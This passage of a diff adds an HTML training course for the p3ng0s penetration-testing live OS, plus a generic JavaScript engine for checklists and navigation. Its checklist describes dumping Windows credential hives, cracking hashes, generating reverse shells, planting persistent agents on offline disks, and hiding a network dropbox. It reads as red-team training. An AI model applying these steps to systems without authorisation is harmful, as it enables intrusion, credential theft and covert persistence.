+sudo systemctl status openvpn-client@dmenu-ovpn.service
+</pre>
+<img src="https://leosmith.wtf/rice/img/dmenu_ovpn.png" alt="dmenu VPN profile picker" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Documentation menu — Alt+Shift+m</div>
+<p>Lists every man page on the system; pick one, read it. Engagement-specific docs are printable to PDF via <code>:print</code> in zathura — notably <code>p3ng0s-target</code> (every tmux session with its variables) and <code>p3ng0s-network</code> (all network info of the machine). A walk-out-the-door snapshot of your state.</p>
+<img src="https://leosmith.wtf/rice/img/dmenu_man.png" alt="dmenu manpage menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Auto-typing menu — Alt+p</div>
+<p>A USB Rubber Ducky equivalent: a curated list of long commands you always forget, auto-typed into the selected window. Essential inside ssh and RDP sessions where none of your dwm shortcuts exist — the target machine receives the keystrokes, not p3ng0s.</p>
+<img src="https://leosmith.wtf/rice/img/dmenu_keyboard.png" alt="Auto-typing command menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+
+<div class="section-head">Windows VM menu — Alt+v</div>
+<p>A "qemu try hard" workflow that replaced VirtualBox (bulky, slow, unscriptable). Deliberately crude: one Windows VM for testing exploits and implants. Setup lives in <code>$HOME/.qemu/</code> — a <code>config.json</code> (<code>ram</code>, <code>cores</code>, <code>vm_file</code> → <code>Windows.img</code>, <code>vm_size</code>, <code>virtio</code> → <code>virtio-win.iso</code>, <code>iso</code> → <code>windows.iso</code>, <code>scripts</code> dir), matching the <code>qemu/</code> LOOT folder. Drop the virtio drivers and installer ISO in place, then use <em>Reset &amp; Recovery</em> to install.</p>
+<ul>
+  <li><strong>USB passthrough</strong> — a udev rule (same pattern as autowifimon) tags devices with <code>TAG+="qemu_usb"</code> in <code>overlay/airootfs/etc/udev/rules.d/97-qemu-compatible-devices.rules</code>; attach them from the menu's Plugin USB entry.</li>
+  <li><strong><code>TAG+="qemu_drive"</code> block devices</strong> unlock USB Boot, <strong>Install to drive</strong> (pick a .iso and install it onto a plugged drive — no second computer needed) and <strong>Capture to VM</strong> (the reverse).</li>
+  <li><strong>Automation</strong> — the qemu management socket at <code>/tmp/qemu-management.sock</code> runs scripts from <code>$HOME/.qemu/scripts</code> (e.g. <code>string hello</code>, <code>set_link virtio-net-pci.0 off</code>, <code>wait 1</code>, <code>string world</code>).</li>
+</ul>
+<img src="https://leosmith.wtf/rice/img/dmenu_win.png" alt="dmenu Windows VM management menu" style="display:block;width:100%;max-width:680px;margin:14px 0;border-radius:10px;border:1px solid rgba(128,128,128,.35);">
+`
+    },
+    {
+      id: 'master-checklist',
+      section: 'MASTER CHECKLIST',
+      title: 'The p3ng0s runbook',
+      sub: 'The whole course compressed into one tickable master checklist — your standard engagement prep.',
+      content: `
+<p>This is the course compressed: build, flash, stage, attack, operate. Work top to bottom for a standard engagement prep — the groups mirror the course phases. Item wording is final: ticks are keyed to the text, so edit sparingly.</p>
+
+<div class="section-head">BUILDING</div>
+<ul class="checklist">
+  <li><input type="checkbox"> Install the p3ng0s build dependencies with pacman on an Arch host (or use the p3ng0s-builder Docker image)</li>
+  <li><input type="checkbox"> Clone https://github.com/p3ng0s/archlive and run ./build.sh, answering the diff, wallpaper, GPU, password and loot prompts</li>
+  <li><input type="checkbox"> Confirm the built .iso appears in ./out/ at the expected size for your GPU and toolset selection</li>
+  <li><input type="checkbox"> Add team operator profiles and shared dotfiles with -o and -u, and stage custom tools via -g tools.json</li>
+  <li><input type="checkbox"> Flash the .iso to a USB stick with sudo ./build.sh -f and create the LOOT partition encrypted</li>
+  <li><input type="checkbox"> Carry your changes as forks and PRs of archlive — never install the live OS to disk</li>
+</ul>
+
+<div class="section-head">BOOT MODES</div>
+<ul class="checklist">
+  <li><input type="checkbox"> Stage loot/hashcat/ with hash.[mode] files, wordlists and rule.rule, then boot and confirm hashcat isolates the system and starts cracking</li>
+  <li><input type="checkbox"> Drop a debug file in a mode folder and confirm you get the pre-execution debug shell and a debug.log after the run</li>
+  <li><input type="checkbox"> Set up a VPS with the stunnel + OpenVPN pair and stage loot/dropbox/ with config, client.ovpn and stunnel.conf</li>
+  <li><input type="checkbox"> Boot a lab machine in dropbox mode and reach it with ssh -L 5901:127.0.0.1:5901, confirming sshd listens only on tun0</li>
+  <li><input type="checkbox"> Connect to the shared dropbox desktop with vncviewer localhost:5901</li>
+  <li><input type="checkbox"> Start p3ng0s-dropbox-nethide.timer and confirm the interface IP rotates on schedule, logging to network_rotate.log</li>
+  <li><input type="checkbox"> Place corporate .cer files in loot/certs/ and confirm they are trusted on the next boot</li>
+  <li><input type="checkbox"> Name registry payloads HIVE_title-of-the-attack.reg in loot/reg/ so os_killer lists them</li>
+  <li><input type="checkbox"> Stage the LOOT extras — bitlocker.txt, luks.txt, agent binaries and notes/ — before the engagement</li>
+</ul>
+
+<div class="section-head">TOOLING</div>
+<ul class="checklist">
+  <li><input type="checkbox"> Write a git-appocalypse tools .json and install your custom toolset into /opt/pentest through -g</li>
+  <li><input type="checkbox"> Generate a ciphered payload with swiss_parse.py cipher and validate the matching decoder snippet runs</li>
+  <li><input type="checkbox"> Generate a base64 reverse-shell list with swiss_parse.py revshell and catch it with the built-in ncat listener in a lab</li>
+  <li><input type="checkbox"> Clone a target-like distro with swiss_parse.py sshdocker into a Dockerfile and rehearse your attacks against it</li>
+</ul>
+
+<div class="section-head">DAILY OPERATION</div>
+<ul class="checklist">
+  <li><input type="checkbox"> Boot a lab Windows box without a LOOT mode, run os_killer from the tty dialog and target the OS partition</li>
+  <li><input type="checkbox"> Bulk-try BitLocker recovery keys from bitlocker.txt and choose read-only or ntfsfix when the drive is dirty</li>
+  <li><input type="checkbox"> Dump SAM/SYSTEM/SECURITY/SOFTWARE, run secretsdump.py, and feed the hashes into loot/hashcat/hash.1000 for the overnight crack chain</li>
+  <li><input type="checkbox"> Run registry attack files against the target hives with os_killer and confirm the agent autostart lands</li>
+  <li><input type="checkbox"> Attack a lab Linux install with os_killer: bulk-try luks.txt keys, chroot in and plant agent.elf as a root systemd service</li>
+  <li><input type="checkbox"> Add your wifi dongle to the autowifimon udev rule by idVendor/idProduct and confirm it enters monitor mode on plug-in</li>
+  <li><input type="checkbox"> Add a display profile to /etc/p3ng0s/display.sh and confirm the wallpaper stretches on hotplug</li>
+  <li><input type="checkbox"> Learn the dwm core keymap: launch apps, spawn terminals, lock the screen and open the VM menu without a mouse</li>
+  <li><input type="checkbox"> Set engagement variables in tmux with set-target and confirm $IP, $USERNAME and $PASSWORD are available in every pane</li>
+  <li><input type="checkbox"> Print the engagement state to PDF with p3ng0s-target and p3ng0s-network via zathura before walking out</li>
+</ul>
+`
+    }
+  ]
+};
+
+</script>
+<!-- ================================================================
+     COURSE-DATA:END
+     Everything below is the generic engine. No course-specific
+     logic lives here — do not edit it for a course.
+     ================================================================ -->
+
+<script>
+(function () {
+'use strict';
+
+/* ---------- guards & normalization ---------- */
+
+var COURSE_MISSING = (typeof COURSE === 'undefined');
+var modules = [];
+var courseId = 'course';
+
+if (!COURSE_MISSING) {
+  courseId = slugify(COURSE.id || COURSE.title || 'course') || 'course';
+  var seen = {};
+  (Array.isArray(COURSE.modules) ? COURSE.modules : []).forEach(function (m, i) {
+    if (!m || typeof m !== 'object') return;
+    var id = String(m.id || ('m' + i)).toLowerCase().replace(/[^a-z0-9-]+/g, '-');
+    if (!id || seen[id]) id = (id || 'm') + '-' + i;
+    seen[id] = true;
+    modules.push({
+      id: id,
+      section: m.section ? String(m.section) : '',
+      title: String(m.title || ('Page ' + (i + 1))),
+      sub: m.sub ? String(m.sub) : '',
+      eyebrow: m.eyebrow ? String(m.eyebrow) : '',
+      content: typeof m.content === 'string' ? m.content : ''
+    });
+  });
+}
+
+function slugify(s) {
+  return String(s).toLowerCase().replace(/[^a-z0-9]+/g, '-').replace(/^-+|-+$/g, '');
+}
+
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, function (c) {
+    return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c];
+  });
+}
+
+function hashText(s) {
+  var h = 5381;
+  for (var i = 0; i < s.length; i++) { h = ((h << 5) + h + s.charCodeAt(i)) >>> 0; }
+  return h.toString(16);
+}
+
+/* ---------- storage ---------- */
+
+var PREFIX = 'skool:';
+var KEY = PREFIX + 'progress:' + courseId;
+var THEME_KEY = PREFIX + 'theme';
+
+function storeGet(k) { try { return localStorage.getItem(k); } catch (e) { return null; } }
+function storeSet(k, v) { try { localStorage.setItem(k, v); } catch (e) {} }
+function storeDel(k) { try { localStorage.removeItem(k); } catch (e) {} }
+
+/* ---------- state ---------- */
+
+var current = 0;
+var done = new Set();
+var checks = {};
+
+function loadState() {
+  var raw = storeGet(KEY);
+  if (!raw) return;
+  try {
+    var p = JSON.parse(raw);
+    if (!p || p.v !== 1) return;
+    var ids = new Set(modules.map(function (m) { return m.id; }));
+    (Array.isArray(p.done) ? p.done : []).forEach(function (id) { if (ids.has(id)) done.add(id); });
+    if (p.checks && typeof p.checks === 'object') {
+      Object.keys(p.checks).forEach(function (mid) {
+        if (ids.has(mid) && p.checks[mid] && typeof p.checks[mid] === 'object') {
+          checks[mid] = p.checks[mid];
+        }
+      });
+    }
+    if (typeof p.current === 'string' && ids.has(p.current)) {
+      current = modules.findIndex(function (m) { return m.id === p.current; });
+    }
+  } catch (e) {}
+}
+
+function save() {
+  storeSet(KEY, JSON.stringify({ v: 1, current: modules[current] ? modules[current].id : null, done: Array.from(done), checks: checks }));
+}
+
+/* ---------- theme ---------- */
+
+var THEME_PROPS = ['--accent', '--accent2', '--danger', '--success',
+                   '--bg', '--bg2', '--bg3', '--bg-hover', '--border',
+                   '--text', '--text-dim', '--text-hi', '--pre-fg', '--btn-primary-fg'];
+var themeMode = 'dark';
+
+function loadTheme() {
+  var saved = storeGet(THEME_KEY);
+  if (saved === 'dark' || saved === 'light') { themeMode = saved; return; }
+  themeMode = 'dark';
+}
+
+function pickThemeProps(o) {
+  var out = {};
+  THEME_PROPS.forEach(function (prop) {
+    var key = prop.slice(2);
+    if (o && o[key]) out[prop] = String(o[key]);
+  });
+  return out;
+}
+
+function applyCourseTheme() {
+  var root = document.documentElement;
+  THEME_PROPS.forEach(function (prop) { root.style.removeProperty(prop); });
+  if (COURSE_MISSING || !COURSE.theme) return;
+  var base = pickThemeProps(COURSE.theme);
+  var over = (themeMode === 'light' && COURSE.theme.light) ? pickThemeProps(COURSE.theme.light)
+           : (themeMode === 'dark'  && COURSE.theme.dark)  ? pickThemeProps(COURSE.theme.dark)
+           : {};
+  Object.keys(over).forEach(function (k) { base[k] = over[k]; });
+  Object.keys(base).forEach(function (k) { root.style.setProperty(k, base[k]); });
+}
+
+function applyTheme() {
+  document.documentElement.setAttribute('data-theme', themeMode);
+  applyCourseTheme();
+  var btn = document.getElementById('theme-toggle');
+  if (btn) btn.textContent = themeMode === 'dark' ? '☾ dark' : '☀ light';
+}
+
+function toggleTheme() {
+  themeMode = themeMode === 'dark' ? 'light' : 'dark';
+  storeSet(THEME_KEY, themeMode);
+  applyTheme();
+}
+
+/* ---------- nav ---------- */
+
+var navItems = [];
+
+function buildNav() {
+  var nav = document.getElementById('nav');
+  var frag = document.createDocumentFragment();
+  var lastSection = null;
+  navItems = [];
+  modules.forEach(function (m, i) {
+    if (m.section !== lastSection) {
+      var lbl = document.createElement('div');
+      lbl.className = 'nav-section-label';
+      lbl.textContent = m.section || 'CONTENT';
+      frag.appendChild(lbl);
+      lastSection = m.section;
+    }
+    var el = document.createElement('div');
+    el.className = 'nav-item';
+    el.innerHTML = '<span class="nav-num">' + String(i).padStart(2, '0') + '</span><span class="nav-title">' + escapeHtml(m.title) + '</span>';
+    el.addEventListener('click', function () { goTo(i); });
+    frag.appendChild(el);
+    navItems.push(el);
+  });
+  nav.innerHTML = '';
+  nav.appendChild(frag);
+}
+
+function updateNav() {
+  navItems.forEach(function (el, i) {
+    el.classList.toggle('active', i === current);
+    el.classList.toggle('done', done.has(modules[i].id));
+  });
+  var act = navItems[current];
+  if (act && act.scrollIntoView) act.scrollIntoView({ block: 'nearest' });
+}
+
+function updateProgress() {
+  var n = modules.length;
+  var pct = n ? Math.round(done.size / n * 100) : 0;
+  document.getElementById('progress-fill').style.width = pct + '%';
+  document.getElementById('p-pct').textContent = pct + '%';
+  document.getElementById('p-count').textContent = done.size + ' / ' + n;
+}
+
+/* ---------- routing ---------- */
+
+function readHash() {
+  var h = decodeURIComponent((location.hash || '').slice(1));
+  var idx = modules.findIndex(function (m) { return m.id === h; });
+  return idx >= 0 ? idx : null;
+}
+
+function writeHash() {
+  if (!modules[current]) return;
+  try { history.replaceState(null, '', '#' + modules[current].id); }
+  catch (e) { location.hash = modules[current].id; }
+}
+
+function goTo(i) {
+  if (i < 0 || i >= modules.length) return;
+  current = i;
+  save();
+  writeHash();
+  render();
+}
+
+/* ---------- page template ---------- */
+
+function headerHtml(m, idx) {
+  var eyebrow = m.eyebrow || ('MODULE ' + String(idx).padStart(2, '0') + (m.section ? ' / ' + m.section.toUpperCase() : ''));
+  return '<div class="module-eyebrow">' + escapeHtml(eyebrow) + '</div>'
+       + '<h1 class="module-title">' + escapeHtml(m.title) + '</h1>'
+       + (m.sub ? '<p class="module-subtitle">' + escapeHtml(m.sub) + '</p>' : '');
+}
+
+function exportBarNode() {
+  var bar = document.createElement('div');
+  bar.className = 'export-bar';
+  bar.innerHTML = '<span class="export-label">CHECKLIST EXPORT</span>'
+    + '<button class="btn small" type="button" id="btn-md">Copy Markdown</button>'
+    + '<button class="btn small" type="button" id="btn-html">Copy HTML</button>'
+    + '<button class="btn small" type="button" id="btn-dl">Download .md</button>'
+    + '<span class="export-stat" id="export-stat"></span>';
+  return bar;
+}
+
+function actionsHtml(m) {
+  var isDone = done.has(m.id);
+  var last = current === modules.length - 1;
+  return '<div class="nav-actions">'
+       + '<button class="btn" id="btn-prev">← Previous</button>'
+       + '<button class="btn complete' + (isDone ? ' is-done' : '') + '" id="btn-complete">' + (isDone ? '✓ Completed — undo' : 'Mark complete') + '</button>'
+       + '<button class="btn primary" id="btn-next"' + (last ? ' disabled' : '') + '>' + (last ? 'End of course' : 'Next →') + '</button>'
+       + '</div>';
+}
+
+function render() {
+  var m = modules[current];
+  var area = document.getElementById('content-area');
+  area.innerHTML = headerHtml(m, current) + m.content + actionsHtml(m);
+  var anchor = area.querySelector('.module-subtitle') || area.querySelector('.module-title') || area.querySelector('.module-eyebrow');
+  if (anchor && area.querySelector('ul.checklist')) {
+    anchor.insertAdjacentElement('afterend', exportBarNode());
+    wireExportButtons();
+  }
+  wirePage(m);
+  updateNav();
+  updateProgress();
+  if (area.querySelector('ul.checklist')) updateExportStat();
+  area.classList.remove('anim');
+  void area.offsetWidth;
+  area.classList.add('anim');
+  document.getElementById('main').scrollTo(0, 0);
+  document.getElementById('sidebar').classList.remove('open');
+}
+
+function wirePage(m) {
+  var area = document.getElementById('content-area');
+
+  area.querySelectorAll('input[type="checkbox"]').forEach(function (cb, i) {
+    var li = cb.closest('li');
+    var label = li ? labelOf(li) : ('box-' + i);
+    var key = hashText(m.id + '|' + label);
+    var box = checks[m.id] || {};
+    cb.checked = !!box[key];
+    cb.dataset.key = key;
+    cb.addEventListener('change', function () {
+      checks[m.id] = checks[m.id] || {};
+      checks[m.id][cb.dataset.key] = cb.checked;
+      save();
+      updateExportStat();
+    });
+  });
+
+  var prev = document.getElementById('btn-prev');
+  if (prev) {
+    prev.disabled = current === 0;
+    prev.addEventListener('click', function () { goTo(current - 1); });
+  }
+  var next = document.getElementById('btn-next');
+  if (next && !next.disabled) next.addEventListener('click', function () { goTo(current + 1); });
+  var comp = document.getElementById('btn-complete');
+  if (comp) comp.addEventListener('click', function () {
+    if (done.has(m.id)) done.delete(m.id); else done.add(m.id);
+    save();
+    render();
+  });
+}
+
+function wireExportButtons() {
+  [['btn-md', copyMarkdown], ['btn-html', copyHtmlExport], ['btn-dl', downloadMarkdown]].forEach(function (pair) {
+    var el = document.getElementById(pair[0]);
+    if (el) el.addEventListener('click', pair[1]);
+  });
+}
+
+function toggleExpand(trigger) {
+  trigger.classList.toggle('open');
+  var body = trigger.nextElementSibling;
+  if (body) body.classList.toggle('open');
+}
+
+window.toggleExpand = toggleExpand;
+
+/* ---------- checklist export ---------- */
+
+function labelOf(li) {
+  if (!li) return '';
+  var clone = li.cloneNode(true);
+  clone.querySelectorAll('input').forEach(function (n) { n.remove(); });
+  return (clone.textContent || '').replace(/\s+/g, ' ').trim();
+}
+
+function checklistGroups() {
+  var area = document.getElementById('content-area');
+  var groups = [];
+  var lastHead = '';
+  area.querySelectorAll('.section-head, ul.checklist').forEach(function (el) {
+    if (el.classList.contains('section-head')) { lastHead = el.textContent.replace(/\s+/g, ' ').trim(); return; }
+    var items = [];
+    el.querySelectorAll(':scope > li').forEach(function (li) {
+      var cb = li.querySelector('input[type="checkbox"]');
+      if (!cb) return;
+      items.push({ checked: cb.checked, text: labelOf(li) });
+    });
+    if (items.length) groups.push({ head: lastHead, items: items });
+  });
+  return groups;
+}
+
+function updateExportStat() {
+  var el = document.getElementById('export-stat');
+  if (!el) return;
+  var total = 0, checked = 0;
+  checklistGroups().forEach(function (g) {
+    g.items.forEach(function (it) { total++; if (it.checked) checked++; });
+  });
+  el.textContent = checked + ' / ' + total + ' checked';
+}
+
+function markdownFromGroups(groups, m) {
+  var out = '# ' + (COURSE ? COURSE.title : 'Course') + ' — ' + m.title + '\n';
+  groups.forEach(function (g) {
+    out += '\n';
+    if (g.head) out += '## ' + g.head + '\n';
+    g.items.forEach(function (it) {
+      out += '- [' + (it.checked ? 'x' : ' ') + '] ' + it.text + '\n';
+    });
+  });
+  return out;
+}
+
+function htmlFromGroups(groups, m) {
+  var date = new Date().toISOString().slice(0, 10);
+  var out = '<!-- exported from skool | ' + (COURSE ? COURSE.title : 'Course') + ' — ' + m.title + ' | ' + date + ' -->\n';
+  groups.forEach(function (g) {
+    if (g.head) out += '<h3>' + escapeHtml(g.head) + '</h3>\n';
+    out += '<ul class="checklist">\n';
+    g.items.forEach(function (it) {
+      out += '  <li><input type="checkbox"' + (it.checked ? ' checked' : '') + '> ' + escapeHtml(it.text) + '</li>\n';
+    });
+    out += '</ul>\n';
+  });
+  return out;
+}
+
+function copyMarkdown() {
+  var m = modules[current];
+  copyText(markdownFromGroups(checklistGroups(), m), 'Markdown');
+}
+
+function copyHtmlExport() {
+  var m = modules[current];
+  copyText(htmlFromGroups(checklistGroups(), m), 'HTML');
+}
+
+function downloadMarkdown() {
+  var m = modules[current];
+  var name = courseId + '-' + m.id + '-checklist.md';
+  var blob = new Blob([markdownFromGroups(checklistGroups(), m)], { type: 'text/markdown' });
+  var url = URL.createObjectURL(blob);
+  var a = document.createElement('a');
+  a.href = url;
+  a.download = name;
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  setTimeout(function () { URL.revokeObjectURL(url); }, 3000);
+  toast('Downloaded ' + name);
+}
+
+/* ---------- clipboard ---------- */
+
+function copyText(text, label) {
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(text).then(
+      function () { toast(label + ' copied to clipboard'); },
+      function () { openCopyModal(text, label); }
+    );
+    return;
+  }
+  openCopyModal(text, label);
+}
+
+function openCopyModal(text, label) {
+  var overlay = document.getElementById('copy-modal');
+  document.getElementById('copy-title').textContent = (label || 'Copy') + ' — clipboard blocked, manual copy';
+  var ta = document.getElementById('copy-textarea');
+  ta.value = text;
+  overlay.hidden = false;
+  ta.focus();
+  ta.select();
+}
+
+function closeModal() { document.getElementById('copy-modal').hidden = true; }
+
+function retryCopy() {
+  var ta = document.getElementById('copy-textarea');
+  ta.focus();
+  ta.select();
+  var ok = false;
+  try { ok = document.execCommand('copy'); } catch (e) {}
+  toast(ok ? 'Copied' : 'Copy failed — select all and copy manually');
+  if (ok) closeModal();
+}
+
+/* ---------- toast ---------- */
+
+var toastTimer = null;
+
+function toast(msg) {
+  var el = document.getElementById('toast');
+  if (!el) {
+    el = document.createElement('div');
+    el.id = 'toast';
+    document.body.appendChild(el);
+  }
+  el.textContent = msg;
+  el.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(function () { el.classList.remove('show'); }, 1800);
+}
+
+/* ---------- reset ---------- */
+
+function resetProgress() {
+  if (!window.confirm('Reset all progress for this course (completed pages + every checkbox)?')) return;
+  done.clear();
+  checks = {};
+  current = 0;
+  storeDel(KEY);
+  writeHash();
+  render();
+  toast('Progress reset');
+}
+
+/* ---------- error screen ---------- */
+
+function showError(msg) {
+  document.getElementById('sidebar-label').textContent = 'SKOOL';
+  document.getElementById('sidebar-title').textContent = 'no course loaded';
+  var area = document.getElementById('content-area');
+  area.innerHTML = '<div class="module-eyebrow">TEMPLATE ERROR</div>'
+    + '<h1 class="module-title">No course data</h1>'
+    + '<p class="module-subtitle">The engine found nothing to render.</p>'
+    + '<div class="callout warn"><div class="c-label">WHAT TO DO</div>' + escapeHtml(msg) + '</div>';
+}
+
+/* ---------- keyboard ---------- */
+
+document.addEventListener('keydown', function (e) {
+  if (e.target && /^(INPUT|TEXTAREA|SELECT)$/.test(e.target.tagName)) return;
+  if (e.key === 'ArrowRight') goTo(current + 1);
+  else if (e.key === 'ArrowLeft') goTo(current - 1);
+});
+
+window.addEventListener('hashchange', function () {
+  var idx = readHash();
+  if (idx !== null && idx !== current) goTo(idx);
+});
+
+/* ---------- init ---------- */
+
+function init() {
+  loadTheme();
+  applyTheme();
+  document.getElementById('theme-toggle').addEventListener('click', toggleTheme);
+  document.getElementById('hamburger').addEventListener('click', function () {
+    document.getElementById('sidebar').classList.toggle('open');
+  });
+  document.getElementById('copy-close').addEventListener('click', closeModal);
+  document.getElementById('copy-retry').addEventListener('click', retryCopy);
+  if (COURSE_MISSING || !modules.length) {
+    showError('Define a course between the COURSE-DATA:START / COURSE-DATA:END markers: const COURSE = { id, label, title, theme, modules: [...] }. The demo block in a fresh copy of template.html is a full example.');
+    return;
+  }
+  document.getElementById('sidebar-label').textContent = COURSE.label || 'COURSE';
+  document.getElementById('sidebar-title').textContent = COURSE.title || 'Untitled course';
+  document.title = COURSE.title || 'skool';
+  loadState();
+  var fromHash = readHash();
+  if (fromHash !== null) current = fromHash;
+  buildNav();
+  document.getElementById('reset-btn').addEventListener('click', resetProgress);
+  render();
+}
+
+init();
+
+})();
+</script>
+</body>
+</html>
